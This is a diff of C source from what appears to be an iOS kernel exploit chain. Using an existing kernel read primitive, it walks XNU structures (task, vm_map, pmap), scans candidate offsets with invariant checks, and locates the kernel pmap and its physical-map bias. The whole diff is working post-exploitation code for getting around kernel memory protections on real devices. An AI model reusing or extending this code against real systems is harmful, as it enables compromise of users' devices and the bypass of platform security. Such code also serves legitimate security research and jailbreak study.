@@ -120,38 +120,100 @@ static uint64_t ds_resolve_task(const ds_branch *branch, uint64_t self_proc, uin
     return ds_kaddr_plausible(task) ? task : 0;
 }
 
-// ── pmap from task: map (0x28, source-pinned) → pmap candidates, bias-consistency ──
+// ── pmap from task: map × pmap candidates, links-invariant + bias-consistency ──
+//
+// Round 51: never trust a single offset. Both hops (task.map, map.pmap) are scanned
+// over their candidate lists and each pair is accepted only when two KERNEL-ENFORCED
+// invariants hold:
+//   1. vm_map self-identification (vm_map.h:207-212 + vm_map.h:566-571): the map's
+//      hdr.links must look like a real user map — links.start (min_offset, map+0x20)
+//      == 0 (vm_map_create gives user maps min_offset 0), links.end (max_offset,
+//      map+0x28) nonzero, > start, and inside the user half (< 2^56; user VAs on
+//      16K iOS end around 0x7FFC0000000). A wrong task.map offset cannot satisfy
+//      this by luck.
+//   2. The (tte, ttep) root-pair geometry of struct pmap (pmap.h:326-331) with
+//      ttep == ml_static_vtop(tte) (pmap.c:2918, verified in xnu-8792.81.2).
+// Every read that goes into the decision is logged, so a device log pinpoints the
+// exact hop that fails (the old silent `continue` cost a whole device round-trip).
+
+static bool ds_user_map_links_ok(uint64_t map) {
+    const uint64_t start = ds_read_or_zero(map + 0x20);   // hdr.links.start (min_offset)
+    const uint64_t end   = ds_read_or_zero(map + 0x28);   // hdr.links.end (max_offset)
+    DS_LOG("chain: map %#llx links start %#llx end %#llx",
+           (unsigned long long)map, (unsigned long long)start, (unsigned long long)end);
+    if (start != 0 || end == 0 || end <= start) { return false; }
+    if ((end >> 56) != 0) { return false; }               // user half only
+    return true;
+}
+
+static bool ds_pmap_root_pair_ok(uint64_t pmap, uint64_t *out_bias, const char **why) {
+    *why = "implausible";
+    if (!ds_kaddr_plausible(pmap)) { return false; }
+    uint64_t tte = ds_read_or_zero(pmap + 0x00);
+    uint64_t ttep = ds_read_or_zero(pmap + 0x08);
+    DS_LOG("chain: pmap %#llx tte %#llx ttep %#llx",
+           (unsigned long long)pmap, (unsigned long long)tte, (unsigned long long)ttep);
+    *why = "tte not a kernel VA";
+    if (!ds_kernel_va(tte)) { return false; }
+    *why = "ttep zero";
+    if (ttep == 0) { return false; }
+    *why = "bias/page";
+    if (tte <= ttep) { return false; }
+    const uint64_t bias = tte - ttep;
+    if (bias < DS_PAGE_SIZE) { return false; }
+    if ((tte & DS_PAGE_MASK) != 0 || (ttep & DS_PAGE_MASK) != 0) { return false; }
+    *out_bias = bias;
+    *why = "ok";
+    return true;
+}
 
 static uint64_t ds_resolve_pmap(const ds_branch *branch, uint64_t task,
                                 uint64_t *out_bias) {
-    for (size_t p = 0; p < ds_map_pmap_count; p++) {
+    for (size_t m = 0; m < ds_task_map_count; m++) {
         if (ds_krw_faulted) { return 0; }
-        uint64_t map = ds_read_or_zero(task + branch->structs.task_map);
+        const uint64_t map_off = ds_task_map_candidates[m];
+        const uint64_t map = ds_read_or_zero(task + map_off);
         if (!ds_kaddr_plausible(map)) {
-            DS_LOG_ERR("chain: task.map (0x%llx) did not read a kernel pointer",
-                       (unsigned long long)branch->structs.task_map);
-            return 0;
+            DS_LOG("chain: task.map@0x%llx = %#llx implausible",
+                   (unsigned long long)map_off, (unsigned long long)map);
+            continue;
         }
-        uint64_t pmap = ds_read_or_zero(map + ds_map_pmap_candidates[p]);
-        if (!ds_kaddr_plausible(pmap)) { continue; }
+        if (!ds_user_map_links_ok(map)) { continue; }
 
-        // struct pmap starts with tte (VA of the root) then ttep (PA of the same page):
-        // pmap.h:329, pmap.c:2947 (ttep = ml_static_vtop(tte)) — a live translation.
-        uint64_t tte = ds_read_or_zero(pmap + 0x00);
-        uint64_t ttep = ds_read_or_zero(pmap + 0x08);
-        if (!ds_kernel_va(tte) || ttep == 0) { continue; }
-        const uint64_t bias = tte - ttep;
-        if (bias < DS_PAGE_SIZE || tte <= ttep) { continue; }
-        if ((tte & DS_PAGE_MASK) != 0 || (ttep & DS_PAGE_MASK) != 0) { continue; }
-
-        DS_LOG("chain: pmap %#llx verified (pmap@+0x%llx, root %#llx, bias %#llx)",
-               (unsigned long long)pmap, (unsigned long long)ds_map_pmap_candidates[p],
-               (unsigned long long)tte, (unsigned long long)bias);
-        ((ds_branch *)branch)->structs.map_pmap = ds_map_pmap_candidates[p];
-        *out_bias = bias;
-        return pmap;
+        for (size_t p = 0; p < ds_map_pmap_count; p++) {
+            if (ds_krw_faulted) { return 0; }
+            const uint64_t pmap = ds_read_or_zero(map + ds_map_pmap_candidates[p]);
+            const char *why = "";
+            uint64_t bias = 0;
+            if (ds_pmap_root_pair_ok(pmap, &bias, &why)) {
+                DS_LOG("chain: pmap %#llx ACCEPTED (map@0x%llx pmap@+0x%llx, root bias %#llx)",
+                       (unsigned long long)pmap, (unsigned long long)map_off,
+                       (unsigned long long)ds_map_pmap_candidates[p], (unsigned long long)bias);
+                ((ds_branch *)branch)->structs.task_map = map_off;
+                ((ds_branch *)branch)->structs.map_pmap = ds_map_pmap_candidates[p];
+                *out_bias = bias;
+                return pmap;
+            }
+            DS_LOG("chain: pmap@+0x%llx = %#llx rejected (%s)",
+                   (unsigned long long)ds_map_pmap_candidates[p],
+                   (unsigned long long)pmap, why);
+        }
     }
-    DS_LOG_ERR("chain: no map.pmap candidate produced a consistent root pair");
+    // Round-51 telemetry: dump the first plausible map's links neighbourhood so the
+    // device log carries the raw ground truth (prev/next/start/end/nentries).
+    for (size_t m = 0; m < ds_task_map_count; m++) {
+        const uint64_t map = ds_read_or_zero(task + ds_task_map_candidates[m]);
+        if (!ds_kaddr_plausible(map)) { continue; }
+        DS_LOG_ERR("chain: MAP DUMP %#llx +0x10 %#llx +0x18 %#llx +0x20 %#llx +0x28 %#llx +0x30 %#llx",
+                   (unsigned long long)map,
+                   (unsigned long long)ds_read_or_zero(map + 0x10),
+                   (unsigned long long)ds_read_or_zero(map + 0x18),
+                   (unsigned long long)ds_read_or_zero(map + 0x20),
+                   (unsigned long long)ds_read_or_zero(map + 0x28),
+                   (unsigned long long)ds_read_or_zero(map + 0x30));
+        break;
+    }
+    DS_LOG_ERR("chain: no (task.map, map.pmap) candidate pair produced a consistent root pair");
     return 0;
 }
 
@@ -190,7 +252,7 @@ static bool ds_test_kernel_pmap(uint64_t pmap, uint64_t bias, uint64_t probe_va,
     return true;
 }
 
-static bool ds_find_kernel_pmap(const ds_branch *branch, uint64_t self_task,
+static bool ds_find_kernel_pmap(uint64_t self_task,
                                 uint64_t kernel_base, uint64_t probe_va,
                                 ds_pmap_candidate *out) {
     // kernel_task's pmap is the kernel pmap. Walk the tasks queue to the sentinel,
@@ -208,7 +270,8 @@ static bool ds_find_kernel_pmap(const ds_branch *branch, uint64_t self_task,
         if (ds_krw_faulted) { return false; }
         uint64_t next = ds_read_or_zero(cur + DS_TASKS_OFFSET);
         if (!ds_kaddr_plausible(next)) {
-            DS_LOG_DEBUG("chain: tasks walk hit a non-kernel value at step %u", step);
+            DS_LOG("chain: tasks walk DIED at step %u: task %#llx +0x30 read %#llx",
+                   step, (unsigned long long)cur, (unsigned long long)next);
             return false;
         }
 
@@ -222,31 +285,42 @@ static bool ds_find_kernel_pmap(const ds_branch *branch, uint64_t self_task,
                 cur = first_task;
                 break;
             }
-            DS_LOG_DEBUG("chain: %#llx in kernel image but prev %#llx ≠ cur — not our sentinel",
-                         (unsigned long long)next, (unsigned long long)head_prev);
+            DS_LOG("chain: %#llx in kernel image but prev %#llx ≠ cur %#llx — not our sentinel",
+                   (unsigned long long)next, (unsigned long long)head_prev,
+                   (unsigned long long)cur);
             return false;
         }
         cur = next;
     }
 
-    // cur = kernel_task. task.map (0x28) → kernel_map → pmap candidates.
-    uint64_t map = ds_read_or_zero(cur + branch->structs.task_map);
-    if (!ds_kaddr_plausible(map)) {
-        DS_LOG_ERR("chain: kernel_task.map did not read a kernel pointer");
-        return false;
-    }
-    for (size_t p = 0; p < ds_map_pmap_count; p++) {
+    // cur = kernel_task. Round 51: scan task.map × map.pmap candidates; the kernel-map
+    // hop is identified by ITS OWN links invariant (kernel map: start inside the kernel
+    // VA range, start < end — vm_map.h:207-212), and the pmap hop by the same
+    // (tte, ttep) geometry + the full alias proof deciding.
+    for (size_t m = 0; m < ds_task_map_count; m++) {
         if (ds_krw_faulted) { return false; }
-        uint64_t pmap = ds_read_or_zero(map + ds_map_pmap_candidates[p]);
-        if (!ds_kaddr_plausible(pmap)) { continue; }
-        uint64_t bias = 0;
-        uint64_t tte = ds_read_or_zero(pmap + 0x00);
-        uint64_t ttep = ds_read_or_zero(pmap + 0x08);
-        if (!ds_kernel_va(tte) || ttep == 0) { continue; }
-        bias = tte - ttep;
-        if (bias < DS_PAGE_SIZE || tte <= ttep) { continue; }
-        if ((tte & DS_PAGE_MASK) != 0 || (ttep & DS_PAGE_MASK) != 0) { continue; }
-        if (ds_test_kernel_pmap(pmap, bias, probe_va, out)) { return true; }
+        const uint64_t map_off = ds_task_map_candidates[m];
+        const uint64_t map = ds_read_or_zero(cur + map_off);
+        if (!ds_kaddr_plausible(map)) { continue; }
+        const uint64_t start = ds_read_or_zero(map + 0x20);
+        const uint64_t end = ds_read_or_zero(map + 0x28);
+        DS_LOG("chain: kernel map@0x%llx %#llx links start %#llx end %#llx",
+               (unsigned long long)map_off, (unsigned long long)map,
+               (unsigned long long)start, (unsigned long long)end);
+        if (!ds_kernel_va(start) || end <= start) { continue; }
+        for (size_t p = 0; p < ds_map_pmap_count; p++) {
+            if (ds_krw_faulted) { return false; }
+            const uint64_t pmap = ds_read_or_zero(map + ds_map_pmap_candidates[p]);
+            const char *why = "";
+            uint64_t bias = 0;
+            if (!ds_pmap_root_pair_ok(pmap, &bias, &why)) {
+                DS_LOG("chain: kernel pmap@+0x%llx = %#llx rejected (%s)",
+                       (unsigned long long)ds_map_pmap_candidates[p],
+                       (unsigned long long)pmap, why);
+                continue;
+            }
+            if (ds_test_kernel_pmap(pmap, bias, probe_va, out)) { return true; }
+        }
     }
     DS_LOG_ERR("chain: kernel pmap candidates did not prove against %#llx", (unsigned long long)probe_va);
     return false;
@@ -281,7 +355,7 @@ int ds_chain_resolve(const ds_branch *branch, uint64_t kernel_base, ds_chain_res
     // kernel_base when pre-split — any kernel address works).
     const uint64_t probe_va = (proc_ro != 0) ? proc_ro : kernel_base;
     ds_pmap_candidate kernel_pmap = {0};
-    if (!ds_find_kernel_pmap(branch, task, kernel_base, probe_va, &kernel_pmap)) {
+    if (!ds_find_kernel_pmap(task, kernel_base, probe_va, &kernel_pmap)) {
         return DS_RC_PHYSMAP;
     }
     out->kernel_pmap = kernel_pmap.pmap;
